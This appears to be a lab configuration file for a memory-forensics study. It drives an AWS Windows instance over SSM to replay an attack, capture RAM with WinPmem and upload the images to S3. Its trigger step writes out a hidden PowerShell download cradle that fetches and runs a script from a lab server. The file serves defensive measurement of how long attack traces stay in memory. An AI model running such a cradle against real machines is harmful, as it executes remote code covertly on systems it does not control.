@@ -1,0 +1,87 @@
+# S01 PowerShell download cradle on an EC2 Windows instance, driven over SSM.
+# Setup: docs/LAB_SETUP.md.  Preview: memhalflife lab run --config lab/configs/s01_aws.toml --dry-run
+#
+# Placeholders in commands use {{double_braces}}: name, key, bucket, prefix, region,
+# scenario, rep, t, plus anything in [vars]. Single braces are left for PowerShell.
+
+scenario = "S01"
+reps = 10                 # attack replicates (n >= 10 for usable confidence intervals)
+control_reps = 2          # same pipeline, no attack: measures noise from the tooling itself
+dataset = "runs"          # controls go to runs_control/
+images = "images"
+image_ext = "raw"
+keep_images = false       # delete the local copy once analysed (hash kept; original stays in S3)
+analyst = "V. Poojari"
+acq_tool = "WinPmem mini x64 rc2 via SSM Run Command"
+warmup_s = 300            # let the box settle after reboot before the attack
+latency_csv = "profiles/latency_samples.csv"
+latency_profile = "cloud_vm_ssm_winpmem"
+vol = "vol"
+yara = "rules/yara/memhalflife.yar"
+
+[driver]
+kind = "aws-ssm"
+region = "eu-west-1"
+instance_id = "i-REPLACE_ME"
+bucket = "REPLACE_ME-memhalflife-images"
+prefix = "memhalflife"
+shell = "powershell"
+reset = "reboot"
+
+[vars]
+payload_url = "http://10.0.1.20:8000/stage.ps1"   # payload_server.py on the Linux lab VM
+winpmem = 'C:\mhl\tools\winpmem_mini_x64_rc2.exe'
+
+[commands]
+# one-off: memhalflife lab cmd setup --config lab/configs/s01_aws.toml
+setup = '''
+$ErrorActionPreference = 'Stop'
+New-Item -ItemType Directory -Force C:\mhl\tools, C:\mhl\img | Out-Null
+Read-S3Object -Region '{{region}}' -BucketName '{{bucket}}' -Key 'tools/winpmem_mini_x64_rc2.exe' -File '{{winpmem}}' | Out-Null
+'setup done'
+'''
+
+# memhalflife lab cmd check --config lab/configs/s01_aws.toml
+check = '''
+"winpmem present: " + (Test-Path '{{winpmem}}')
+"os: " + (Get-CimInstance Win32_OperatingSystem).Caption + " build " + [Environment]::OSVersion.Version
+"RAM GB: " + [math]::Round((Get-CimInstance Win32_ComputerSystem).TotalPhysicalMemory / 1GB, 1)
+"free C: GB: " + [math]::Round((Get-PSDrive C).Free / 1GB, 1)
+"payload server HTTP " + (Invoke-WebRequest -UseBasicParsing '{{payload_url}}' -TimeoutSec 5).StatusCode
+'''
+
+trigger = '''
+$ErrorActionPreference = 'Stop'
+New-Item -ItemType Directory -Force C:\mhl | Out-Null
+Remove-Item C:\mhl\marker.txt -ErrorAction SilentlyContinue
+$c = "IEX (New-Object Net.WebClient).DownloadString('{{payload_url}}')"
+Start-Process -FilePath powershell.exe -ArgumentList '-nop', '-w', 'hidden', '-c', $c
+$deadline = (Get-Date).AddSeconds(90)
+while (-not (Test-Path C:\mhl\marker.txt)) {
+  if ((Get-Date) -gt $deadline) { throw 'stage never ran: is payload_server.py reachable?' }
+  Start-Sleep -Milliseconds 250
+}
+'mhl-attack-complete'
+'''
+
+control = '''
+New-Item -ItemType Directory -Force C:\mhl | Out-Null
+Set-Content C:\mhl\marker.txt 'control run'
+'mhl-control-complete'
+'''
+
+acquire = '''
+$ErrorActionPreference = 'Stop'
+$img = 'C:\mhl\img\{{name}}.raw'
+New-Item -ItemType Directory -Force C:\mhl\img | Out-Null
+& '{{winpmem}}' $img | Out-Null
+if (-not (Test-Path $img)) { throw 'winpmem produced no image' }
+(Get-FileHash -Algorithm SHA256 $img).Hash
+'''
+
+fetch = '''
+$ErrorActionPreference = 'Stop'
+$img = 'C:\mhl\img\{{name}}.raw'
+Write-S3Object -Region '{{region}}' -BucketName '{{bucket}}' -Key '{{key}}' -File $img
+Remove-Item $img
+'''
